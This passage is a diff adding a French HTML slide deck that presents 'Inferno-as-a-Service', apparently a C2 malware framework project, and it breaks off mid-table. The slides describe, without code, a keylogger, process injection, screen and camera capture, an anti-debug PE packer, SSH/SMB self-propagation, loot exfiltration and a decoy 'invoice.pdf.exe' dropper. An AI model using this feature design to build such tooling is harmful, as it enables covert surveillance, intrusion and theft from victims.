@@ -1,0 +1,2360 @@
+<!DOCTYPE html>
+<html font-sans lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1.0">
+<title>Inferno-as-a-Service — Revue d'Architecture</title>
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/reveal.js@4.3.1/dist/reveal.css">
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/reveal.js@4.3.1/dist/theme/black.css">
+<script src="https://cdn.tailwindcss.com"></script>
+<script>tailwind.config={theme:{extend:{colors:{primary:'#00ff41',accent:'#00e5ff',warn:'#ffb700',error:'#ff2a2a',surface:'#030708',card:'rgba(8,16,11,0.75)',border:'rgba(0,255,65,0.25)'},fontFamily:{mono:['Share Tech Mono','Consolas','monospace'],sans:['Orbitron','Inter','sans-serif']}}}}</script>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;600;700;800;900&family=Share+Tech+Mono&family=Inter:wght@300;400;600;700&display=swap" rel="stylesheet">
+<script src="https://cdnjs.cloudflare.com/ajax/libs/gsap/3.12.5/gsap.min.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/mermaid@10.9.6/dist/mermaid.min.js"></script>
+<script src="https://unpkg.com/lucide@latest"></script>
+<link rel="stylesheet" href="styles.css">
+</head>
+<body>
+
+<!-- HTML5 Pluie Matrix Canvas -->
+<canvas id="matrix-canvas"></canvas>
+
+<!-- Barre d'outils Cyber HUD -->
+<div id="cyber-toolbar">
+  <div class="status-dot"></div>
+  <button id="btn-toggle-matrix" class="cyber-btn active" title="Activer/Désactiver Pluie Matrix (Touche: M)"><i data-lucide="binary" class="w-3.5 h-3.5"></i> Matrix</button>
+  <button id="btn-toggle-sound" class="cyber-btn" title="Activer/Désactiver le Son Cyber (Touche: S)"><i data-lucide="volume-2" class="w-3.5 h-3.5"></i> Audio: <span class="sound-status">DÉSACTIVÉ</span></button>
+  <button id="btn-toggle-fullscreen" class="cyber-btn" title="Plein Écran"><i data-lucide="maximize" class="w-3.5 h-3.5"></i></button>
+</div>
+
+<div class="reveal"><div class="slides">
+
+<!-- ═══════════ CINÉMATIQUE DIAPOSITIVE 1 (SÉQUENCE 3 SCÈNES) ═══════════ -->
+<section class="title-slide" data-background="#020403">
+<div class="title-slide-container relative z-10 max-w-5xl mx-auto h-[660px] flex items-center justify-center">
+
+  <!-- ── SCÈNE 1 : Boucle Vidéo HD Post de Travail Hacker ── -->
+  <div id="scene-1" class="absolute inset-0 flex flex-col items-center justify-center transition-all duration-700">
+    <div class="relative w-full h-full rounded border border-[rgba(0,255,65,0.35)] overflow-hidden shadow-[0_0_35px_rgba(0,255,65,0.25)] group">
+      
+      <!-- Lecteur Vidéo HD avec Image de Repli -->
+      <video id="hacker-video-scene1" autoplay loop muted playsinline poster="hacker_workstation.png" class="w-full h-full object-cover rounded">
+        <source src="hacker_typing.mp4" type="video/mp4">
+        <img src="hacker_workstation.png" alt="Poste de travail hacker" class="w-full h-full object-cover rounded">
+      </video>
+
+      <!-- Effet de lueur clavier RGB -->
+      <div class="absolute bottom-[12%] left-[28%] w-[44%] h-[24%] rounded-full bg-[rgba(0,255,65,0.18)] blur-2xl animate-typing-glow pointer-events-none"></div>
+      
+      <!-- Effet de reflet d'écran -->
+      <div class="absolute top-[18%] left-[18%] w-[38%] h-[42%] bg-[rgba(0,229,255,0.14)] blur-3xl animate-screen-flicker pointer-events-none"></div>
+
+      <div class="absolute inset-0 bg-gradient-to-t from-[#020403] via-transparent to-[#020403]/40"></div>
+    </div>
+  </div>
+
+  <!-- ── SCÈNE 2 : Écran de Contrôle & Terminal Git Clone ── -->
+  <div id="scene-2" class="absolute inset-0 hidden opacity-0 flex flex-col items-center justify-center transition-all duration-700">
+    <div class="relative w-full h-full rounded border border-[rgba(0,255,65,0.35)] overflow-hidden shadow-[0_0_35px_rgba(0,255,65,0.25)] flex items-center justify-center p-6">
+      <img src="hacker_monitor_screen.png" alt="Écran de contrôle hacker" class="absolute inset-0 w-full h-full object-cover filter brightness-75">
+      <div class="absolute inset-0 bg-[#020403]/60 backdrop-blur-[2px]"></div>
+      
+      <!-- Fenêtre de terminal C2 -->
+      <div class="relative z-10 terminal w-full max-w-2xl shadow-[0_0_30px_rgba(0,0,0,0.95)] border border-[rgba(0,255,65,0.4)]">
+        <div class="terminal-bar bg-[rgba(0,20,10,0.9)]">
+          <span class="terminal-dot" style="background:#ff5f56"></span>
+          <span class="terminal-dot" style="background:#ffbd2e"></span>
+          <span class="terminal-dot" style="background:#27c93f"></span>
+          <span class="text-[#55775c] text-xs ml-2 font-mono">root@inferno — c2-terminal</span>
+        </div>
+        <div class="terminal-body text-sm min-h-[140px] font-mono leading-relaxed p-4">
+          <div class="text-[#55775c] text-xs mb-2">// INITIALISATION DU RÉCUPÉRATION DU DÉPÔT C2</div>
+          <span class="prompt">root@inferno:~$</span> <span id="typed-cmd-scene2" class="highlight text-white font-bold"></span><span class="terminal-cursor"></span><br>
+          <span id="cmd-output-scene2" class="output hidden mt-2 block text-xs leading-relaxed"></span>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ── SCÈNE 3 : Titre du Projet & Cartes d'Architecture Agrandies ── -->
+  <div id="scene-3" class="absolute inset-0 hidden opacity-0 flex flex-col items-center justify-center transition-all duration-700">
+    <div class="glass-panel w-full max-w-4xl p-7 text-center border border-[rgba(0,255,65,0.4)] shadow-[0_0_40px_rgba(0,255,65,0.2)]">
+      
+      <div id="title-details-scene3" class="flex flex-col items-center">
+        <!-- Logo Crâne Officiel du GUI -->
+        <div class="mb-2">
+          <img id="title-skull-scene3" src="branding_skull.png" alt="Crâne Inferno C2" class="w-20 h-20 object-contain filter drop-shadow-[0_0_20px_rgba(0,255,65,0.75)] hover:scale-110 transition duration-500">
+        </div>
+
+        <!-- Titre Principal -->
+        <h1 id="title-heading-scene3" class="text-3xl md:text-4xl font-bold tracking-tight text-white mb-1">Inferno-as-a-Service</h1>
+        
+        <!-- Sous-titre -->
+        <p class="subtitle font-mono text-xs md:text-sm text-[#99bb9e] mt-0.5 max-w-xl leading-relaxed">
+          Framework C2 Distribué · Protocole Malléable · Agent Multiplateforme
+        </p>
+
+        <div class="cyber-divider w-3/4 my-3"></div>
+
+        <!-- Badges Techniques -->
+        <div class="flex flex-wrap justify-center gap-2 mb-4">
+          <span class="badge badge-complete"><i data-lucide="check" class="w-3 h-3"></i> C++17</span>
+          <span class="badge badge-complete"><i data-lucide="check" class="w-3 h-3"></i> Qt6 GUI</span>
+          <span class="badge badge-complete"><i data-lucide="check" class="w-3 h-3"></i> OpenSSL 3</span>
+          <span class="badge badge-complete"><i data-lucide="check" class="w-3 h-3"></i> AES-256-GCM</span>
+          <span class="badge badge-complete"><i data-lucide="check" class="w-3 h-3"></i> nghttp2</span>
+          <span class="badge badge-complete"><i data-lucide="check" class="w-3 h-3"></i> PostgreSQL 16</span>
+        </div>
+
+        <!-- Grille de Cartes d'Architecture avec Retournement 3D (Crâne Branding -> Contenu) -->
+        <div class="grid grid-cols-2 md:grid-cols-4 gap-3.5 mt-1 w-full">
+          
+          <!-- Carte 1: 9 Cercles d'Ingénierie -->
+          <div class="cyber-card-container h-[190px] w-full relative overflow-hidden">
+            <div class="cyber-card-inner cyber-card-flip w-full h-full">
+              <!-- Face A: Crâne Branding -->
+              <div class="cyber-card-face cyber-card-front glass-panel cyber-card p-3.5 border border-[rgba(0,255,65,0.45)] shadow-[0_0_20px_rgba(0,255,65,0.2)] flex flex-col items-center justify-between absolute inset-0 w-full h-full">
+                <span class="text-[9px] font-mono text-primary/80 uppercase tracking-widest block">// INFERNO.C2 :: AUTH</span>
+                <img src="branding_skull.png" alt="Crâne Inferno C2" class="w-16 h-16 object-contain filter drop-shadow-[0_0_15px_rgba(0,255,65,0.85)] my-auto animate-pulse">
+                <span class="font-mono text-[10px] text-primary font-bold tracking-widest">// CERCLES 1–9</span>
+              </div>
+              <!-- Face B: Contenu Technique -->
+              <div class="cyber-card-face cyber-card-back glass-panel cyber-card p-3.5 text-center border border-[rgba(0,255,65,0.45)] shadow-[0_0_20px_rgba(0,255,65,0.25)] flex flex-col items-center justify-between absolute inset-0 w-full h-full">
+                <span class="text-[9px] font-mono text-primary/90 uppercase tracking-widest block">// C2.CIRCLES :: 9/9</span>
+                <div class="w-9 h-9 rounded-full bg-[rgba(0,255,65,0.18)] flex items-center justify-center mx-auto text-primary border border-[rgba(0,255,65,0.5)] shadow-[0_0_12px_rgba(0,255,65,0.3)]">
+                  <i data-lucide="orbit" class="w-4 h-4"></i>
+                </div>
+                <div class="font-mono text-xs font-bold text-white">9 Cercles d'Ingénierie</div>
+                <div class="font-mono text-[10px] text-[#a0cfa6] leading-snug">Du moteur socket Limbo à la propagation Treachery</div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Carte 2: Boucles POSIX & Win32 -->
+          <div class="cyber-card-container h-[190px] w-full relative overflow-hidden">
+            <div class="cyber-card-inner cyber-card-flip w-full h-full">
+              <!-- Face A: Crâne Branding -->
+              <div class="cyber-card-face cyber-card-front glass-panel cyber-card p-3.5 border border-[rgba(0,229,255,0.45)] shadow-[0_0_20px_rgba(0,229,255,0.2)] flex flex-col items-center justify-between absolute inset-0 w-full h-full">
+                <span class="text-[9px] font-mono text-accent/80 uppercase tracking-widest block">// INFERNO.C2 :: AUTH</span>
+                <img src="branding_skull.png" alt="Crâne Inferno C2" class="w-16 h-16 object-contain filter drop-shadow-[0_0_15px_rgba(0,229,255,0.85)] my-auto animate-pulse">
+                <span class="font-mono text-[10px] text-accent font-bold tracking-widest">// POSIX / WIN32</span>
+              </div>
+              <!-- Face B: Contenu Technique -->
+              <div class="cyber-card-face cyber-card-back glass-panel cyber-card p-3.5 text-center border border-[rgba(0,229,255,0.45)] shadow-[0_0_20px_rgba(0,229,255,0.25)] flex flex-col items-center justify-between absolute inset-0 w-full h-full">
+                <span class="text-[9px] font-mono text-accent/90 uppercase tracking-widest block">// POSIX.IO :: SELECT</span>
+                <div class="w-9 h-9 rounded-full bg-[rgba(0,229,255,0.18)] flex items-center justify-center mx-auto text-accent border border-[rgba(0,229,255,0.5)] shadow-[0_0_12px_rgba(0,229,255,0.3)]">
+                  <i data-lucide="cpu" class="w-4 h-4"></i>
+                </div>
+                <div class="font-mono text-xs font-bold text-white">Boucles POSIX &amp; Win32</div>
+                <div class="font-mono text-[10px] text-[#a0cfa6] leading-snug">Événements select() non-bloquants &amp; keepalive 30/10s</div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Carte 3: Protocole Malléable -->
+          <div class="cyber-card-container h-[190px] w-full relative overflow-hidden">
+            <div class="cyber-card-inner cyber-card-flip w-full h-full">
+              <!-- Face A: Crâne Branding -->
+              <div class="cyber-card-face cyber-card-front glass-panel cyber-card p-3.5 border border-[rgba(255,183,0,0.45)] shadow-[0_0_20px_rgba(255,183,0,0.2)] flex flex-col items-center justify-between absolute inset-0 w-full h-full">
+                <span class="text-[9px] font-mono text-warn/80 uppercase tracking-widest block">// INFERNO.C2 :: AUTH</span>
+                <img src="branding_skull.png" alt="Crâne Inferno C2" class="w-16 h-16 object-contain filter drop-shadow-[0_0_15px_rgba(255,183,0,0.85)] my-auto animate-pulse">
+                <span class="font-mono text-[10px] text-warn font-bold tracking-widest">// PROTOCOLE C2</span>
+              </div>
+              <!-- Face B: Contenu Technique -->
+              <div class="cyber-card-face cyber-card-back glass-panel cyber-card p-3.5 text-center border border-[rgba(255,183,0,0.45)] shadow-[0_0_20px_rgba(255,183,0,0.25)] flex flex-col items-center justify-between absolute inset-0 w-full h-full">
+                <span class="text-[9px] font-mono text-warn/90 uppercase tracking-widest block">// VAR.MASK :: AES-GCM</span>
+                <div class="w-9 h-9 rounded-full bg-[rgba(255,183,0,0.18)] flex items-center justify-center mx-auto text-warn border border-[rgba(255,183,0,0.5)] shadow-[0_0_12px_rgba(255,183,0,0.3)]">
+                  <i data-lucide="shield-alert" class="w-4 h-4"></i>
+                </div>
+                <div class="font-mono text-xs font-bold text-white">Protocole Malléable</div>
+                <div class="font-mono text-[10px] text-[#a0cfa6] leading-snug">En-têtes masqués XOR 10B VAR_0-2 &amp; 24 opcodes</div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Carte 4: Furtivité & Évasion -->
+          <div class="cyber-card-container h-[190px] w-full relative overflow-hidden">
+            <div class="cyber-card-inner cyber-card-flip w-full h-full">
+              <!-- Face A: Crâne Branding -->
+              <div class="cyber-card-face cyber-card-front glass-panel cyber-card p-3.5 border border-[rgba(255,42,42,0.45)] shadow-[0_0_20px_rgba(255,42,42,0.2)] flex flex-col items-center justify-between absolute inset-0 w-full h-full">
+                <span class="text-[9px] font-mono text-error/80 uppercase tracking-widest block">// INFERNO.C2 :: AUTH</span>
+                <img src="branding_skull.png" alt="Crâne Inferno C2" class="w-16 h-16 object-contain filter drop-shadow-[0_0_15px_rgba(255,42,42,0.85)] my-auto animate-pulse">
+                <span class="font-mono text-[10px] text-error font-bold tracking-widest">// STEALTH / EVASION</span>
+              </div>
+              <!-- Face B: Contenu Technique -->
+              <div class="cyber-card-face cyber-card-back glass-panel cyber-card p-3.5 text-center border border-[rgba(255,42,42,0.45)] shadow-[0_0_20px_rgba(255,42,42,0.25)] flex flex-col items-center justify-between absolute inset-0 w-full h-full">
+                <span class="text-[9px] font-mono text-error/90 uppercase tracking-widest block">// PE.STUB :: LZ4+XOR</span>
+                <div class="w-9 h-9 rounded-full bg-[rgba(255,42,42,0.18)] flex items-center justify-center mx-auto text-error border border-[rgba(255,42,42,0.5)] shadow-[0_0_12px_rgba(255,42,42,0.3)]">
+                  <i data-lucide="ghost" class="w-4 h-4"></i>
+                </div>
+                <div class="font-mono text-xs font-bold text-white">Furtivité &amp; Évasion</div>
+                <div class="font-mono text-[10px] text-[#a0cfa6] leading-snug">Packer PE LZ4+XOR, injection DYLD &amp; jitter 5-15s</div>
+              </div>
+            </div>
+          </div>
+
+        </div>
+      </div>
+    </div>
+  </div>
+
+</div>
+</section>
+
+<!-- ═══════════ DIAPOSITIVE 2 : PRÉSENTATION DU PROJET ═══════════ -->
+<section data-background="#020403" class="slide-overview">
+<div class="relative z-10 max-w-5xl mx-auto">
+  
+  <div class="flex items-center justify-between mb-2">
+    <h2 class="text-2xl md:text-3xl font-bold text-white tracking-tight flex items-center gap-2">
+      <i data-lucide="shield" class="w-7 h-7 text-primary animate-pulse"></i> Présentation du Projet
+    </h2>
+    <span class="font-mono text-xs text-primary/80 border border-[rgba(0,255,65,0.4)] px-3 py-1 rounded bg-[rgba(0,255,65,0.08)]">
+      // OVERVIEW :: C2_FRAMEWORK
+    </span>
+  </div>
+
+  <div class="glass-panel p-5 border border-[rgba(0,255,65,0.35)] shadow-[0_0_25px_rgba(0,255,65,0.15)]">
+    
+    <!-- Phrase Descriptive Courte avec Police 18px (text-lg) -->
+    <p class="text-white/95 text-base md:text-lg mb-4 font-mono leading-relaxed bg-[rgba(0,20,10,0.75)] p-3.5 rounded border-l-4 border-primary shadow-[0_0_15px_rgba(0,255,65,0.1)]">
+      Inferno est un framework C2 distribué hautement furtif (GUI Qt6 / C++17) s'appuyant sur <span class="text-primary font-bold">2 couches de transport dédiées</span>.
+    </p>
+
+    <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+      
+      <!-- Colonne 1: Objectifs Principaux (Animation Déchiffrement Bytecode) -->
+      <div class="glass-panel p-4 md:p-5 border border-[rgba(0,255,65,0.35)] bg-[rgba(6,15,9,0.85)] flex flex-col justify-between">
+        <div>
+          <h3 class="text-sm md:text-base font-mono text-primary font-bold mb-3 flex items-center gap-2 border-b border-[rgba(0,255,65,0.25)] pb-2">
+            <i data-lucide="binary" class="w-5 h-5 text-primary animate-pulse"></i> 
+            Objectifs Principaux // DÉCHIFFREMENT
+          </h3>
+
+          <ul class="space-y-2.5 text-xs md:text-sm font-mono text-white leading-relaxed">
+            <li class="flex items-start gap-2">
+              <span class="text-sm font-bold text-primary shrink-0 mt-0.5">01.</span>
+              <span class="bytecode-scramble" data-scramble-text="Gestion centralisée des agents distants via serveur GUI Qt6">0x7F 0x3A 0x8E 0x12 0x90 0xBC 0x44</span>
+            </li>
+            <li class="flex items-start gap-2">
+              <span class="text-sm font-bold text-primary shrink-0 mt-0.5">02.</span>
+              <span class="bytecode-scramble" data-scramble-text="Protocole binaire évolutif & malléable (XOR 10B & AES-256-GCM)">0x9A 0xEE 0x31 0x07 0xD4 0x88 0x11</span>
+            </li>
+            <li class="flex items-start gap-2">
+              <span class="text-sm font-bold text-primary shrink-0 mt-0.5">03.</span>
+              <span class="bytecode-scramble" data-scramble-text="Multiplexage réseau non-bloquant (TCP select & HTTP/2 nghttp2)">0x12 0x9B 0x77 0xC0 0xFE 0x33 0xAA</span>
+            </li>
+            <li class="flex items-start gap-2">
+              <span class="text-sm font-bold text-primary shrink-0 mt-0.5">04.</span>
+              <span class="bytecode-scramble" data-scramble-text="Persistance & Forensic automatisé PostgreSQL 16 (UUID & Loot)">0x55 0xA1 0x8C 0x3E 0xD9 0x02 0x77</span>
+            </li>
+            <li class="flex items-start gap-2">
+              <span class="text-sm font-bold text-primary shrink-0 mt-0.5">05.</span>
+              <span class="bytecode-scramble" data-scramble-text="Extraction d'intelligence en temps réel (Regex, Luhn & Backspace)">0x33 0xBB 0x12 0xF4 0x88 0xC2 0x09</span>
+            </li>
+            <li class="flex items-start gap-2">
+              <span class="text-sm font-bold text-primary shrink-0 mt-0.5">06.</span>
+              <span class="bytecode-scramble" data-scramble-text="Persistance multiplateforme & mouvement latéral SSH/SMB">0xAA 0x90 0x11 0xE5 0x44 0x77 0x88</span>
+            </li>
+          </ul>
+        </div>
+
+        <div class="mt-3 pt-2 border-t border-[rgba(0,255,65,0.15)] flex justify-between items-center text-[11px] font-mono text-[#55775c]">
+          <span>STATUS: BYTECODE_DECRYPTED</span>
+          <span class="text-primary font-bold">100% VERIFIED</span>
+        </div>
+      </div>
+
+      <!-- Colonne 2: Capacités Clés (Avec Windows/macOS Injection & Screen/Camera Capture) -->
+      <div class="glass-panel p-4 md:p-5 border border-[rgba(0,229,255,0.35)] bg-[rgba(4,12,18,0.85)] flex flex-col justify-between">
+        <div>
+          <!-- Badge Header avec Image Crâne Branding -->
+          <div class="flex items-center justify-between mb-3 border-b border-[rgba(0,229,255,0.25)] pb-2">
+            <h3 class="text-sm md:text-base font-mono text-accent font-bold flex items-center gap-2">
+              <i data-lucide="cpu" class="w-5 h-5 text-accent animate-pulse"></i> 
+              Capacités Clés du Système
+            </h3>
+            <img src="branding_skull.png" alt="Crâne Inferno C2" class="w-12 h-12 object-contain filter drop-shadow-[0_0_12px_rgba(0,229,255,0.85)] hover:scale-110 transition duration-300 animate-pulse">
+          </div>
+
+          <ul class="space-y-2 text-xs md:text-sm font-mono text-white leading-relaxed">
+            <li class="flex items-center gap-2.5">
+              <div class="w-7 h-7 rounded-lg bg-[rgba(0,229,255,0.18)] flex items-center justify-center text-accent shrink-0 border border-[rgba(0,229,255,0.4)] shadow-[0_0_10px_rgba(0,229,255,0.2)]">
+                <i data-lucide="terminal" class="w-4 h-4 text-accent animate-pulse"></i>
+              </div>
+              <span>Exécution shell distante fractionnée (4096B)</span>
+            </li>
+            <li class="flex items-center gap-2.5">
+              <div class="w-7 h-7 rounded-lg bg-[rgba(0,229,255,0.18)] flex items-center justify-center text-accent shrink-0 border border-[rgba(0,229,255,0.4)] shadow-[0_0_10px_rgba(0,229,255,0.2)]">
+                <i data-lucide="fingerprint" class="w-4 h-4 text-accent animate-icon-pulse"></i>
+              </div>
+              <span>Identification d'agent par empreinte UUID matérielle</span>
+            </li>
+            <li class="flex items-center gap-2.5">
+              <div class="w-7 h-7 rounded-lg bg-[rgba(0,229,255,0.18)] flex items-center justify-center text-accent shrink-0 border border-[rgba(0,229,255,0.4)] shadow-[0_0_10px_rgba(0,229,255,0.2)]">
+                <i data-lucide="keyboard" class="w-4 h-4 text-accent animate-pulse"></i>
+              </div>
+              <span>Keylogger OS natif (CGEventTap/WH_KBD/evdev)</span>
+            </li>
+            <li class="flex items-center gap-2.5">
+              <div class="w-7 h-7 rounded-lg bg-[rgba(255,42,42,0.18)] flex items-center justify-center text-error shrink-0 border border-[rgba(255,42,42,0.4)] shadow-[0_0_10px_rgba(255,42,42,0.2)]">
+                <i data-lucide="syringe" class="w-4 h-4 text-error animate-pulse"></i>
+              </div>
+              <span>Injection multiplateforme (macOS DYLD_INSERT &amp; Windows DLL/PE)</span>
+            </li>
+            <li class="flex items-center gap-2.5">
+              <div class="w-7 h-7 rounded-lg bg-[rgba(0,229,255,0.18)] flex items-center justify-center text-accent shrink-0 border border-[rgba(0,229,255,0.4)] shadow-[0_0_10px_rgba(0,229,255,0.2)]">
+                <i data-lucide="camera" class="w-4 h-4 text-accent animate-pulse"></i>
+              </div>
+              <span>Captures d'écran (CGDisplay/GDI) &amp; flux vidéo caméra (JPEG Loot)</span>
+            </li>
+            <li class="flex items-center gap-2.5">
+              <div class="w-7 h-7 rounded-lg bg-[rgba(255,183,0,0.18)] flex items-center justify-center text-warn shrink-0 border border-[rgba(255,183,0,0.4)] shadow-[0_0_10px_rgba(255,183,0,0.2)]">
+                <i data-lucide="shield-alert" class="w-4 h-4 text-warn animate-pulse"></i>
+              </div>
+              <span>Packer PE Windows LZ4+XOR &amp; callbacks TLS anti-debug (PEB/rdtsc)</span>
+            </li>
+            <li class="flex items-center gap-2.5">
+              <div class="w-7 h-7 rounded-lg bg-[rgba(255,183,0,0.18)] flex items-center justify-center text-warn shrink-0 border border-[rgba(255,183,0,0.4)] shadow-[0_0_10px_rgba(255,183,0,0.2)]">
+                <i data-lucide="share-2" class="w-4 h-4 text-warn animate-spin-slow"></i>
+              </div>
+              <span>Propagation autonome par mouvement latéral SSH/SMB</span>
+            </li>
+            <li class="flex items-center gap-2.5">
+              <div class="w-7 h-7 rounded-lg bg-[rgba(0,255,65,0.18)] flex items-center justify-center text-primary shrink-0 border border-[rgba(0,255,65,0.4)] shadow-[0_0_10px_rgba(0,255,65,0.2)]">
+                <i data-lucide="database" class="w-4 h-4 text-primary animate-pulse"></i>
+              </div>
+              <span>Persistance PostgreSQL 16 &amp; exfiltration binaire Loot (BYTEA)</span>
+            </li>
+          </ul>
+        </div>
+
+        <div class="mt-3 pt-2 border-t border-[rgba(0,229,255,0.15)] flex justify-between items-center text-[11px] font-mono text-[#55775c]">
+          <span>ENG.LEVEL: CIRCLES_1_TO_9</span>
+          <span class="text-accent font-bold">C++17 HARDENED</span>
+        </div>
+      </div>
+
+    </div>
+  </div>
+</div>
+</section>
+
+<!-- ═══════════ DIAPOSITIVE 3 : ARCHITECTURE DES COMPOSANTS ═══════════ -->
+<section data-background="#020403" class="slide-architecture">
+<div class="relative z-10 max-w-5xl mx-auto">
+  
+  <div class="flex items-center justify-between mb-2">
+    <h2 class="text-2xl md:text-3xl font-bold text-white tracking-tight flex items-center gap-2">
+      <i data-lucide="layers" class="w-7 h-7 text-primary animate-pulse"></i> Architecture des Composants
+    </h2>
+    <span class="font-mono text-xs text-primary/80 border border-[rgba(0,255,65,0.4)] px-3 py-1 rounded bg-[rgba(0,255,65,0.08)]">
+      // SYSTEM_DESIGN :: EXHAUSTIVE
+    </span>
+  </div>
+
+  <div class="space-y-4">
+    
+    <!-- 1. Liste des Piliers d'Architecture & Évasion (Au lieu du bloc de texte) -->
+    <div class="glass-panel p-4 border border-[rgba(0,255,65,0.35)] shadow-[0_0_20px_rgba(0,255,65,0.12)]">
+      <h3 class="text-sm font-mono text-primary font-bold mb-2.5 flex items-center gap-2 border-b border-[rgba(0,255,65,0.2)] pb-1.5 uppercase tracking-wider">
+        <i data-lucide="shield-check" class="w-4 h-4 text-primary animate-pulse"></i> Piliers d'Architecture &amp; Mesures d'Évasion Avancées
+      </h3>
+      <div class="grid grid-cols-1 md:grid-cols-2 gap-3 text-xs font-mono text-white leading-relaxed">
+        <ul class="space-y-2">
+          <li class="flex items-start gap-2">
+            <i data-lucide="arrow-right-circle" class="w-3.5 h-3.5 text-accent shrink-0 mt-0.5"></i>
+            <span><strong class="text-accent">2 Couches de Transport :</strong> Sockets TCP bruts POSIX/Win32 (<code class="text-primary">select()</code> non-bloquant) &amp; Client HTTP/2 (<code class="text-accent">nghttp2</code>).</span>
+          </li>
+          <li class="flex items-start gap-2">
+            <i data-lucide="arrow-right-circle" class="w-3.5 h-3.5 text-accent shrink-0 mt-0.5"></i>
+            <span><strong class="text-accent">Protocole Binaire Malléable :</strong> Masquage XOR 10B (VAR_0-2, sans magic byte) &amp; Chiffrement <code class="text-primary">AES-256-GCM</code>.</span>
+          </li>
+          <li class="flex items-start gap-2">
+            <i data-lucide="arrow-right-circle" class="w-3.5 h-3.5 text-accent shrink-0 mt-0.5"></i>
+            <span><strong class="text-accent">Injection Multiplateforme :</strong> Injection macOS <code class="text-error">DYLD_INSERT</code> avec persistance TCC &amp; Injection Windows DLL/PE.</span>
+          </li>
+        </ul>
+        <ul class="space-y-2">
+          <li class="flex items-start gap-2">
+            <i data-lucide="arrow-right-circle" class="w-3.5 h-3.5 text-accent shrink-0 mt-0.5"></i>
+            <span><strong class="text-accent">Dropper / Wrapper Leurre :</strong> Extraction discrète de l'agent dans AppData/Edge, lancement shim &amp; ouverture PDF leurre.</span>
+          </li>
+          <li class="flex items-start gap-2">
+            <i data-lucide="arrow-right-circle" class="w-3.5 h-3.5 text-accent shrink-0 mt-0.5"></i>
+            <span><strong class="text-accent">Packer PE &amp; Anti-Debug :</strong> Chiffrement PE LZ4+XOR, callbacks TLS &amp; temporisation <code class="text-warn">rdtsc</code> / détection PEB.</span>
+          </li>
+          <li class="flex items-start gap-2">
+            <i data-lucide="arrow-right-circle" class="w-3.5 h-3.5 text-accent shrink-0 mt-0.5"></i>
+            <span><strong class="text-accent">Télémétrie Média &amp; Furtivité :</strong> Captures d'écran (CGDisplay/GDI), flux vidéo caméra &amp; jitter d'exécution 5–15s.</span>
+          </li>
+        </ul>
+      </div>
+    </div>
+
+    <!-- 2. Carte Dédiée au Tableau des Composants Réels du Projet -->
+    <div class="glass-panel p-4 border border-[rgba(0,229,255,0.35)] bg-[rgba(4,12,18,0.85)] shadow-[0_0_20px_rgba(0,229,255,0.12)]">
+      <h3 class="text-sm font-mono text-accent font-bold mb-2.5 flex items-center gap-2 border-b border-[rgba(0,229,255,0.2)] pb-1.5 uppercase tracking-wider">
+        <i data-lucide="box" class="w-4 h-4 text-accent animate-pulse"></i> Matrice des Composants Réels du Codebase (Arborescence Project)
+      </h3>
+      <div class="overflow-x-auto custom-scrollbar">
+        <table class="w-full text-xs font-mono border-collapse">
+          <thead>
+            <tr class="bg-[rgba(0,229,255,0.12)] text-accent border-b border-[rgba(0,229,255,0.3)]">
+              <th class="p-2 text-left">Composant</th>
+              <th class="p-2 text-left">Dossier</th>
+              <th class="p-2 text-left">Rôle &amp; Implémentation Technique</th>
+            </tr>
+          </thead>
+          <tbody class="divide-y divide-[rgba(0,229,255,0.15)] text-white">
+            <tr class="hover:bg-[rgba(0,229,255,0.05)]">
+              <td class="p-2 font-bold text-primary flex items-center gap-1.5"><i data-lucide="code" class="w-3.5 h-3.5 text-primary"></i> Common Library</td>
+              <td class="p-2 text-accent">common/</td>
+              <td class="p-2 text-[#b0dfb6]">Réseau POSIX/Winsock, MalleablePacketHeader, CryptoContext (AES-256-GCM), ITransport interface</td>
+            </tr>
+            <tr class="hover:bg-[rgba(0,229,255,0.05)]">
+              <td class="p-2 font-bold text-accent flex items-center gap-1.5"><i data-lucide="monitor" class="w-3.5 h-3.5 text-accent"></i> Serveur GUI Qt6</td>
+              <td class="p-2 text-accent">server/</td>
+              <td class="p-2 text-[#b0dfb6]">Interface Qt6 7 panneaux (Agents, Telemetry, Keylog, Intel, Injection, Media, Propagation) + PostgreSQL 16</td>
+            </tr>
+            <tr class="hover:bg-[rgba(0,229,255,0.05)]">
+              <td class="p-2 font-bold text-warn flex items-center gap-1.5"><i data-lucide="bot" class="w-3.5 h-3.5 text-warn"></i> Agent Client Natif</td>
+              <td class="p-2 text-accent">client/</td>
+              <td class="p-2 text-[#b0dfb6]">Binaire autonome (main.cpp) + dylib/DLL d'injection, KeyLogger OS, ScreenCapture &amp; ShellExecutor</td>
+            </tr>
+            <tr class="hover:bg-[rgba(0,229,255,0.05)]">
+              <td class="p-2 font-bold text-error flex items-center gap-1.5"><i data-lucide="file-text" class="w-3.5 h-3.5 text-error"></i> Dropper / Wrapper</td>
+              <td class="p-2 text-accent">wrapper/</td>
+              <td class="p-2 text-[#b0dfb6]">Binaire leurre invoice.pdf.exe avec extraction AppData/Edge, injection Tier 1/2 &amp; ouverture PDF leurre</td>
+            </tr>
+            <tr class="hover:bg-[rgba(0,229,255,0.05)]">
+              <td class="p-2 font-bold text-warn flex items-center gap-1.5"><i data-lucide="lock" class="w-3.5 h-3.5 text-warn"></i> Packer PE Windows</td>
+              <td class="p-2 text-accent">packer/</td>
+              <td class="p-2 text-[#b0dfb6]">Post-processeur PE Windows : chiffrement LZ4+XOR des sections, callback TLS &amp; anti-débogage (PEB/rdtsc)</td>
+            </tr>
+            <tr class="hover:bg-[rgba(0,229,255,0.05)]">
+              <td class="p-2 font-bold text-primary flex items-center gap-1.5"><i data-lucide="check-circle" class="w-3.5 h-3.5 text-primary"></i> Suites de Tests</td>
+              <td class="p-2 text-accent">tests/</td>
+              <td class="p-2 text-[#b0dfb6]">26 suites Catch2 TDD (Sockets, Crypto, DB PostgreSQL, Keylog, Luhn) + Test E2E macOS DYLD_INSERT</td>
+            </tr>
